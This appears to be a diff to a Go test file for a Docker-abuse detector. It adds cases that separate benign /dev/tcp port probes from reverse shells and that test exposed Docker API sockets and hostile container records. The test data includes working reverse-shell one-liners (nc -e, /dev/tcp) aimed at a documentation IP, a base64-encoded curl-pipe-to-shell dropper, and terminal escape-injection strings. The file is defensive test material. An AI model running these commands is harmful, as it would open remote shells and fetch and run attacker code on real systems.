@@ -3,6 +3,7 @@ package dockerabuse
 import (
 	"os"
 	"path/filepath"
+	"strconv"
 	"strings"
 	"testing"
 
@@ -203,6 +204,15 @@ func TestCommands(t *testing.T) {
 		{name: "b64run", host: plainHost, args: []string{"-c", "echo Y3VybCBodHRwOi8vMTkyLjAuMi4xMC9hLnNoIHwgc2gK | base64 -d | sh"}, want: check.Suspicious},
 		// Unpacking a certificate given on the command line is not a dropper.
 		{name: "b64cert", host: plainHost, args: []string{"-c", "echo LS0tLS1CRUdJTiBDRVJUSUZJQ0FURS0tLS0tCk1JSUJrVENCK3dJSkFMMQ== | base64 -d > /certs/ca.pem && exec app"}, want: check.Review},
+		// bash's /dev/tcp as a port probe (wait for the database, a health
+		// check without curl) is not a reverse shell.
+		{name: "wait-db", host: plainHost, args: []string{"-c", "until (echo > /dev/tcp/db/5432) 2>/dev/null; do sleep 1; done; exec node server.js"}, none: true},
+		{name: "probe-http", host: plainHost, args: []string{"-c", "exec 3<>/dev/tcp/127.0.0.1/8080 && echo -e 'GET /health HTTP/1.1\\r\\n\\r\\n' >&3 && cat <&3 | grep -q UP"}, none: true},
+		{name: "probe-timeout", host: plainHost, args: []string{"-c", "timeout 5 bash -c 'cat < /dev/null > /dev/tcp/localhost/9200' >/dev/null 2>&1 || exit 1"}, none: true},
+		{name: "revshell-sh-i", host: plainHost, args: []string{"-c", "/bin/sh -i 5<> /dev/tcp/192.0.2.10/4444 0<&5 1>&5 2>&5"}, want: check.Suspicious},
+		{name: "revshell-exec", host: plainHost, args: []string{"-c", "exec 5<>/dev/tcp/192.0.2.10/4444; cat <&5 | while read line; do $line 2>&5 >&5; done"}, want: check.Suspicious},
+		{name: "revshell-fd", host: plainHost, args: []string{"-c", "0<&196;exec 196<>/dev/tcp/192.0.2.10/4444; sh <&196 >&196 2>&196"}, want: check.Suspicious},
+		{name: "revshell-nc", host: plainHost, args: []string{"-c", "nc 192.0.2.10 4444 -e /bin/sh"}, want: check.Suspicious},
 		{name: "plain", host: plainHost, args: []string{"-c", "apk add --no-cache curl && while true; do curl -fsS http://localhost/health > /tmp/h.log; sleep 60; done"}, none: true},
 		{name: "roroot-chroot", host: `{"Binds":["/:/host:ro"],"Privileged":false}`, args: []string{"-c", "chroot /host df -h"}, want: check.Info},
 		{name: "rwroot-chroot", host: `{"Binds":["/:/host"],"Privileged":false}`, args: []string{"-c", "chroot /host sh -c 'id'"}, want: check.Suspicious},
@@ -416,6 +426,10 @@ func TestAPI(t *testing.T) {
 			"/etc/systemd/system/docker.service.d/20-close.conf": "[Service]\nExecStart=\nExecStart=/usr/bin/dockerd -H fd://\n"}, none: true},
 		{name: "socket-port", files: map[string]string{"/etc/systemd/system/docker.socket.d/tcp.conf": "[Socket]\nListenStream=2375\n"}, key: "api:[::]:2375", want: check.Suspicious},
 		{name: "socket-loopback", files: map[string]string{"/etc/systemd/system/docker.socket.d/tcp.conf": "[Socket]\nListenStream=127.0.0.1:2375\n"}, key: "api:127.0.0.1:2375", want: check.Review},
+		// A separate socket unit that feeds docker.service (older guides: docker-tcp.socket).
+		{name: "socket-other-unit", files: map[string]string{"/etc/systemd/system/docker-tcp.socket": "[Unit]\nDescription=Docker Socket for the API\n[Socket]\nListenStream=2375\nBindIPv6Only=both\nService=docker.service\n[Install]\nWantedBy=sockets.target\n"}, key: "api:[::]:2375", want: check.Suspicious},
+		{name: "socket-unrelated", files: map[string]string{"/etc/systemd/system/myapp.socket": "[Socket]\nListenStream=8080\n"}, none: true},
+		{name: "json-bom", files: map[string]string{daemonJSON: "\xef\xbb\xbf" + `{"hosts":["tcp://0.0.0.0:2375"]}`}, key: "api:0.0.0.0:2375", want: check.Suspicious},
 		{name: "not-json", files: map[string]string{daemonJSON: `{"hosts": [`}, none: true},
 	}
 	for _, c := range cases {
@@ -524,5 +538,49 @@ func TestParseHost(t *testing.T) {
 	}
 	if l, _ := parseHost("tcp://0.0.0.0", true); l.port != 2376 {
 		t.Errorf("default TLS port = %d", l.port)
+	}
+}
+
+// TestHostileRecords: the records are files root can write. Nothing in them
+// may reach the terminal as an escape sequence or a line break, and odd or
+// huge records must not stop the check.
+func TestHostileRecords(t *testing.T) {
+	fs := installed(t)
+	dir := "/var/lib/docker/containers/"
+	fs.File(dir+"a1/config.v2.json", `{"Name":"/evil\n[9] MALICIOUS fake\u001b[31m line\r","Path":"sh","Args":["-c","curl http://x/a|sh\n\u001b[2Jhidden"],"Created":"\u001b[0m","Config":{"Image":"al\npine\u0007","Env":["X=curl http://x/a|sh\u001b[1m"]}}`, 0o600)
+	fs.File(dir+"a2/config.v2.json", strings.Repeat("\x00\xff\x7fELF", 100000), 0o600)
+	fs.File(dir+"a3/config.v2.json", `{"Name":["x"],"Args":"notalist"}`, 0o600)
+	fs.File(dir+"a4/config.v2.json", cfg("typed", "alpine", "sleep", "1"), 0o600)
+	fs.File(dir+"a4/hostconfig.json", `{"Privileged":"yes","Binds":"/:/h","CapAdd":{"a":1}}`, 0o600)
+	fs.File(dir+"a5/config.v2.json", strings.Repeat(" ", maxConfig+1), 0o600)
+	var mp []string
+	for i := 0; i < 3000; i++ {
+		mp = append(mp, `"/m`+strconv.Itoa(i)+`":{"Source":"/etc","Destination":"/m`+strconv.Itoa(i)+`","RW":true,"Type":"bind"}`)
+	}
+	fs.File(dir+"a6/config.v2.json", `{"Name":"/many","Path":"sleep","Args":["`+strings.Repeat("x", 300000)+`"],"MountPoints":{`+strings.Join(mp, ",")+`}}`, 0o600)
+	fs.Symlink("/etc/passwd", dir+"a7")
+	ctx := fs.Context()
+	got := checktest.Run(t, Check{}, ctx)
+	checktest.Want(t, got, check.Suspicious, "container:evil")
+	many := checktest.Want(t, got, check.Review, "container:many")
+	if len(many.Reason) > 1500 || len(many.Title) > 300 {
+		t.Errorf("unbounded text: title %d bytes, reason %d bytes", len(many.Title), len(many.Reason))
+	}
+	if len(got) != 2 {
+		t.Errorf("want 2 findings, got\n%s", checktest.Dump(got))
+	}
+	for _, f := range got {
+		texts := []string{f.Key, f.Title, f.Reason, f.Benign}
+		for _, v := range f.Evidence {
+			texts = append(texts, v)
+		}
+		for _, s := range texts {
+			if strings.ContainsAny(s, "\x1b\n\r\x07") {
+				t.Errorf("%s: control character in %q", f.Key, s)
+			}
+		}
+	}
+	if n := strings.Join(ctx.Notes(), "\n"); !strings.Contains(n, "3 containers could not be read") {
+		t.Errorf("notes = %q", n)
 	}
 }
